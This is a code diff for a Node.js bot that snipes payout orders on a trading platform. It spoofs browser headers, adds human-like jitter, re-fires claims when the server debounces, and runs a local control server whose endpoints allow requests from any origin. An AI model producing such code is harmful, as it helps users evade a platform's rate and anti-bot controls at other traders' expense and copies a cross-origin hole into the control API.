+          const parsed = JSON.parse(raw);
+          let d = parsed.data;
+          if (typeof d === 'string') {
+            try { d = JSON.parse(d); } catch {}
+          }
+          if (parsed.type === 'PAYOUT_ACCEPTED_BY_ANOTHER_TRADER') {
+            const takenId = d?.payoutId || d?.id;
+            if (takenId) {
+              if (this.reprobeTimers.has(takenId)) {
+                clearTimeout(this.reprobeTimers.get(takenId));
+                this.reprobeTimers.delete(takenId);
+              }
+              this.debounceAttempts.delete(takenId);
+              this.failedIds.set(takenId, Date.now() + 60000);
+              this.recentOrders.delete(takenId);
+              this.pivotToNextOrder(takenId);
+            }
+            return;
+          }
+          if (
+            parsed.type === 'PAYOUT_STATUS_CHANGED' ||
+            parsed.type === 'PAYOUT_CONFIRMED' ||
+            parsed.type === 'PAYOUT_COMPLETED' ||
+            parsed.type === 'PAYOUT_CANCELLED' ||
+            parsed.type === 'PAYOUT_REJECTED' ||
+            parsed.type === 'PAYOUT_PAID'
+          ) {
+            if (this.activeProcessingCount > 0) {
+              this.activeProcessingCount = Math.max(0, this.activeProcessingCount - 1);
+              this.broadcastSnapshot();
+            }
+            return;
+          }
+          const p = d?.payout || d;
+          payoutId = payoutId || d?.payoutId || p?.id || p?.payoutId || d?.id;
+          const fallbackAmt = Number(d?.fiatAmount || p?.fiatAmount || p?.buyAmount || p?.amount || d?.buyAmount || d?.amount || 0);
+          if (fallbackAmt > 0) fiatAmount = fallbackAmt;
+        } catch {}
+      }
+    }
+
+    if (!payoutId || fiatAmount <= 0) return;
+    if (this.inFlight.has(payoutId) || this.claimedIds.has(payoutId) || this.quarantinedInFlight.has(payoutId)) return;
+    if (this.seenPayoutIds.has(payoutId)) return;
+
+    this.seenPayoutIds.add(payoutId);
+    if (this.seenPayoutIds.size > 500) {
+      this.seenPayoutIds.delete(this.seenPayoutIds.keys().next().value);
+    }
+
+    this.recentOrders.set(payoutId, { id: payoutId, fiatAmount, timestamp: Date.now() });
+    if (this.recentOrders.size > 25) {
+      this.recentOrders.delete(this.recentOrders.keys().next().value);
+    }
+
+    if (this.isPaused || !this.isAmountInFilter(fiatAmount)) return;
+    if (this.activeProcessingCount >= this.maxProcessingCap) return;
+    if (this.minutePaceCooldownEnabled && Date.now() < this.minutePaceUntil) return;
+
+    const currentEpoch = this.engineEpoch;
+    const delay = this.generateReflexDelay();
+    if (delay <= 0) {
+      this.dispatchClaimSingleBuffer(payoutId, fiatAmount, currentEpoch);
+    } else {
+      const timer = setTimeout(() => {
+        this.pendingJitterTimers.delete(timer);
+        if (this.isPaused || this.engineEpoch !== currentEpoch || this.claimedIds.has(payoutId) || this.inFlight.has(payoutId)) return;
+        const failExp = this.failedIds.get(payoutId);
+        if (failExp && Date.now() < failExp) return;
+        this.dispatchClaimSingleBuffer(payoutId, fiatAmount, currentEpoch);
+      }, delay);
+      this.pendingJitterTimers.add(timer);
+    }
+  }
+
+  evaluateBufferedOrders() {
+    if (this.isPaused || !this.token || this.recentOrders.size === 0) return;
+    if (this.activeProcessingCount >= this.maxProcessingCap) return;
+    if (this.minutePaceCooldownEnabled && Date.now() < this.minutePaceUntil) return;
+
+    const currentEpoch = this.engineEpoch;
+    const now = Date.now();
+    for (const [id, ord] of Array.from(this.recentOrders.entries()).reverse()) {
+      if (now - (ord.timestamp || 0) > 12000) {
+        this.recentOrders.delete(id);
+        continue;
+      }
+      if (this.claimedIds.has(id) || this.inFlight.has(id) || this.quarantinedInFlight.has(id)) continue;
+      const failExp = this.failedIds.get(id);
+      if (failExp && now < failExp) continue;
+      if (!this.isAmountInFilter(ord.fiatAmount)) continue;
+      this.dispatchClaimSingleBuffer(id, ord.fiatAmount, currentEpoch);
+      break;
+    }
+  }
+
+  pivotToNextOrder(contestedId) {
+    if (this.isPaused || this.inFlight.size > 0) return;
+    const currentEpoch = this.engineEpoch;
+    const now = Date.now();
+    for (const [id, ord] of this.recentOrders.entries()) {
+      if (now - ord.timestamp > 12000) {
+        this.recentOrders.delete(id);
+        continue;
+      }
+      if (id === contestedId || this.claimedIds.has(id) || this.inFlight.has(id) || this.failedIds.has(id)) continue;
+      if (this.isAmountInFilter(ord.fiatAmount)) {
+        this.dispatchClaimSingleBuffer(id, ord.fiatAmount, currentEpoch);
+        break;
+      }
+    }
+  }
+
+  dispatchClaimSingleBuffer(orderId, fiatAmount, capturedEpoch = null) {
+    if (this.isPaused || (capturedEpoch !== null && capturedEpoch !== this.engineEpoch)) return false;
+    if (this.minutePaceCooldownEnabled && Date.now() < this.minutePaceUntil) return false;
+    if (Date.now() < this.simultaneousCooldownUntil) return false;
+    if (this.activeProcessingCount >= this.maxProcessingCap) return false;
+    if (this.maxSessionWins > 0 && this.sessionWinsCount >= this.maxSessionWins) {
+      this.pauseEngine(`AUTO_STOP_${this.maxSessionWins}_WINS`);
+      return false;
+    }
+    if (!orderId || typeof orderId !== 'string' || orderId.length < 8) return false;
+    if (this.claimedIds.has(orderId)) return false;
+    if (this.inFlight.size >= this.h2Pool.length && !this.inFlight.has(orderId)) return false;
+
+    const nowMs = Date.now();
+    if (nowMs - this.lastClaimDispatchTime < 100) return false;
+    this.lastClaimDispatchTime = nowMs;
+
+    const failExp = this.failedIds.get(orderId);
+    if (failExp && nowMs < failExp) return false;
+
+    const client = this.getHealthyH2Client();
+    if (!client || client.destroyed) return false;
+
+    this.inFlight.add(orderId);
+    const t0 = performance.now();
+    const reqPath = `${this.pathPrefix}${orderId}${this.pathSuffix}`;
+
+    try {
+      const reqHeaders = {
+        ':method': 'POST',
+        ':path': reqPath,
+        authorization: `Bearer ${this.token}`,
+        'content-type': 'application/json',
+        'content-length': '2',
+        accept: 'application/json, text/plain, */*',
+        'accept-language': 'en-US,en;q=0.9',
+        origin: this.targetOrigin,
+        referer: `${this.targetOrigin}/pwa/app/buy`,
+        'user-agent': BROWSER_UA
+      };
+      if (this.cookies) reqHeaders.cookie = this.cookies;
+
+      const req = client.request(reqHeaders, { endStream: false });
+      let timedOut = false;
+
+      req.setTimeout(2000, () => {
+        timedOut = true;
+        try { req.close(http2.constants.NGHTTP2_CANCEL); } catch {}
+        this.inFlight.delete(orderId);
+        this.quarantinedInFlight.delete(orderId);
+        this.failedIds.set(orderId, Date.now() + 60000);
+        this.initHttp2Pool();
+      });
+
+      req.end('{}');
+
+      let responseData = '';
+      let statusCode = 0;
+      req.on('response', (headers) => { statusCode = headers[':status']; });
+      req.on('data', (chunk) => { responseData += chunk; });
+      req.on('end', () => {
+        if (timedOut) return;
+        const latency = Number((performance.now() - t0).toFixed(2));
+        const wasQuarantined = this.quarantinedInFlight.has(orderId);
+        this.inFlight.delete(orderId);
+        this.quarantinedInFlight.delete(orderId);
+
+        let body = null;
+        try { body = JSON.parse(responseData); } catch {}
+
+        if (statusCode === 200 || statusCode === 201) {
+          if (this.reprobeTimers.has(orderId)) {
+            clearTimeout(this.reprobeTimers.get(orderId));
+            this.reprobeTimers.delete(orderId);
+          }
+          this.debounceAttempts.delete(orderId);
+          this.claimedIds.add(orderId);
+          this.failedIds.delete(orderId);
+          this.recentOrders.delete(orderId);
+          this.claimsToday += 1;
+          this.sessionWinsCount += 1;
+          this.totalFiatClaimed += Number(fiatAmount || 0);
+          this.consecutiveErrors = 0;
+          this.activeProcessingCount += 1;
+
+          if (this.minutePaceCooldownEnabled) {
+            this.minutePaceUntil = Date.now() + this.minutePaceDurationMs;
+          }
+          if (this.maxSessionWins > 0 && this.sessionWinsCount >= this.maxSessionWins) {
+            this.pauseEngine(`AUTO_STOP_${this.maxSessionWins}_WINS`);
+          }
+
+          this.log('CLAIM', `WON ${orderId.slice(0, 8)} (₹${fiatAmount}) in ${latency}ms${wasQuarantined ? ' [post-stop]' : ''}`);
+          this.broadcastSse({
+            type: 'CLAIM_SUCCESS',
+            order: { id: orderId, fiatAmount, latency },
+            status: this.getStatusSnapshot()
+          });
+          this.broadcastSnapshot();
+          return;
+        }
+
+        this.recentOrders.delete(orderId);
+        if (wasQuarantined || this.isPaused) return;
+
+        const lower = responseData.toLowerCase();
+        const isAuthErr = statusCode === 401 || statusCode === 403 || lower.includes('unauthorized') || lower.includes('token');
+        const isDebounce = statusCode === 429 && (body?.error === 'ERROR_DEBOUNCE' || responseData.includes('processed'));
+
+        if (isDebounce) {
+          const attempts = (this.debounceAttempts.get(orderId) || 0) + 1;
+          this.debounceAttempts.set(orderId, attempts);
+          if (attempts <= this.maxDebounceAttempts) {
+            const delay = Math.max(60, this.reprobeDelayMs + Math.floor(Math.random() * 4));
+            this.failedIds.set(orderId, Date.now() + delay);
+            const reprobeEpoch = this.engineEpoch;
+            const timer = setTimeout(() => {
+              this.reprobeTimers.delete(orderId);
+              if (!this.isPaused && this.engineEpoch === reprobeEpoch && !this.claimedIds.has(orderId) && !this.inFlight.has(orderId)) {
+                this.failedIds.delete(orderId);
+                this.dispatchClaimSingleBuffer(orderId, fiatAmount, reprobeEpoch);
+              }
+            }, delay);
+            this.reprobeTimers.set(orderId, timer);
+          } else {
+            this.failedIds.set(orderId, Date.now() + 30000);
+            this.debounceAttempts.delete(orderId);
+          }
+          this.pivotToNextOrder(orderId);
+        } else if (statusCode === 424 || lower.includes('simultaneous')) {
+          this.failedIds.set(orderId, Date.now() + 60000);
+          this.simultaneousCooldownUntil = Date.now() + 15000;
+          this.pivotToNextOrder(orderId);
+        } else if (isAuthErr) {
+          this.consecutiveErrors += 1;
+          this.failedIds.set(orderId, Date.now() + 20000);
+          if (this.username && this.password) {
+            this.renewTokenOverlapping().catch(() => {});
+          }
+        } else {
+          this.failedIds.set(orderId, Date.now() + 30000);
+          this.pivotToNextOrder(orderId);
+        }
+
+        if (this.consecutiveErrors >= this.maxConsecutiveErrors) {
+          this.pauseEngine('CONSECUTIVE_ERRORS');
+        }
+      });
+
+      req.on('error', () => {
+        this.inFlight.delete(orderId);
+        this.quarantinedInFlight.delete(orderId);
+        this.consecutiveErrors += 1;
+        this.failedIds.set(orderId, Date.now() + 5000);
+      });
+    } catch {
+      this.inFlight.delete(orderId);
+      this.quarantinedInFlight.delete(orderId);
+    }
+    return true;
+  }
+
+  readJsonBody(req) {
+    return new Promise((resolve, reject) => {
+      let body = '';
+      req.on('data', (chunk) => {
+        body += chunk;
+        if (body.length > 1e6) req.destroy();
+      });
+      req.on('end', () => {
+        try {
+          resolve(body ? JSON.parse(body) : {});
+        } catch (err) {
+          reject(err);
+        }
+      });
+      req.on('error', reject);
+    });
+  }
+
+  sendJson(res, statusCode, payload) {
+    res.writeHead(statusCode, { 'Content-Type': 'application/json', 'Cache-Control': 'no-store' });
+    res.end(JSON.stringify(payload));
+  }
+
+  startServer() {
+    if (this.server) return Promise.resolve(this.server);
+
+    this.server = http.createServer(async (req, res) => {
+      res.setHeader('Access-Control-Allow-Origin', '*');
+      res.setHeader('Access-Control-Allow-Methods', 'GET, POST, OPTIONS');
+      res.setHeader('Access-Control-Allow-Headers', 'Content-Type, Authorization');
+
+      if (req.method === 'OPTIONS') {
+        res.writeHead(204);
+        return res.end();
+      }
+
+      const pathname = (req.url || '/').split('?')[0];
+
+      if (pathname === '/health' && req.method === 'GET') {
+        return this.sendJson(res, 200, { ok: true, ...this.getStatusSnapshot() });
+      }
+
+      if (pathname === '/events' && req.method === 'GET') {
+        res.writeHead(200, {
+          'Content-Type': 'text/event-stream',
+          'Cache-Control': 'no-cache',
+          Connection: 'keep-alive'
+        });
+        res.write(`data: ${JSON.stringify({ type: 'SNAPSHOT', status: this.getStatusSnapshot() })}\n\n`);
+        this.sseClients.add(res);
+        req.on('close', () => this.sseClients.delete(res));
+        res.on('error', () => this.sseClients.delete(res));
+        return;
+      }
+
+      if (pathname === '/login' && req.method === 'POST') {
+        try {
+          const data = await this.readJsonBody(req);
+          if (data.token) {
+            if (data.username) this.username = String(data.username).trim();
+            const result = await this.activateSession(data.token, data.cookies || null);
+            return this.sendJson(res, result.status, result);
+          }
+          const result = await this.loginWithCredentials(data);
+          return this.sendJson(res, result.status, result);
+        } catch {
+          return this.sendJson(res, 400, { ok: false, error: 'Invalid JSON request.' });
+        }
+      }
+
+      if (pathname === '/logout' && req.method === 'POST') {
+        this.logout();
+        return this.sendJson(res, 200, { ok: true, status: this.getStatusSnapshot() });
+      }
+
+      if (pathname === '/start' && req.method === 'POST') {
+        const result = this.startEngine();
+        return this.sendJson(res, result.ok ? 200 : 400, result);
+      }
+
+      if (pathname === '/stop' && req.method === 'POST') {
+        const result = this.pauseEngine('USER_STOP');
+        return this.sendJson(res, 200, result);
+      }
+
+      if (pathname === '/filter' && req.method === 'POST') {
+        try {
+          const data = await this.readJsonBody(req);
+          const status = this.updateFilter(data);
+          return this.sendJson(res, 200, { ok: true, status });
+        } catch {
+          return this.sendJson(res, 400, { ok: false, error: 'Invalid filter payload.' });
+        }
+      }
+
+      if (pathname === '/reset-wins' && req.method === 'POST') {
+        this.claimsToday = 0;
+        this.sessionWinsCount = 0;
+        this.totalFiatClaimed = 0;
+        this.broadcastSnapshot();
+        return this.sendJson(res, 200, { ok: true, status: this.getStatusSnapshot() });
+      }
+
+      if (req.method === 'GET') {
+        const distDir = path.resolve(path.dirname(fileURLToPath(import.meta.url)), '..', 'dist');
+        const relPath = pathname === '/' ? 'index.html' : pathname.replace(/^\/+/, '');
+        const safePath = path.resolve(distDir, relPath);
+        if (safePath.startsWith(distDir) && fs.existsSync(safePath) && fs.statSync(safePath).isFile()) {
+          const ext = path.extname(safePath).toLowerCase();
+          const mimeTypes = {
+            '.html': 'text/html; charset=utf-8',
+            '.js': 'application/javascript; charset=utf-8',
+            '.css': 'text/css; charset=utf-8',
+            '.svg': 'image/svg+xml',
+            '.png': 'image/png',
+            '.ico': 'image/x-icon'
+          };
+          res.writeHead(200, { 'Content-Type': mimeTypes[ext] || 'application/octet-stream' });
+          return fs.createReadStream(safePath).pipe(res);
+        }
+      }
+
+      return this.sendJson(res, 404, { ok: false, error: 'Not found' });
+    });
+
+    return new Promise((resolve, reject) => {
+      const onError = (err) => {
+        this.server = null;
+        reject(err);
+      };
+      this.server.once('error', onError);
+      this.server.listen(this.port, '127.0.0.1', () => {
+        this.server.removeListener('error', onError);
+        const addr = this.server.address();
+        this.port = typeof addr === 'object' && addr ? addr.port : this.port;
+        this.startRenderKeepalive();
+        this.log('IPC', `Local PC Engine listening on http://127.0.0.1:${this.port}`);
+        resolve(this.server);
+      });
+    });
+  }
+
+  stopServer() {
+    this.stopRenderKeepalive();
+    this.logout();
+    if (!this.server) return Promise.resolve();
+    return new Promise((resolve) => {
+      this.server.close(() => {
+        this.server = null;
+        resolve();
+      });
+    });
+  }
+}
+
+const isMain = process.argv[1] && import.meta.url === pathToFileURL(process.argv[1]).href;
+if (isMain) {
+  const engine = new SingularityEngine();
+  engine.startServer();
+}
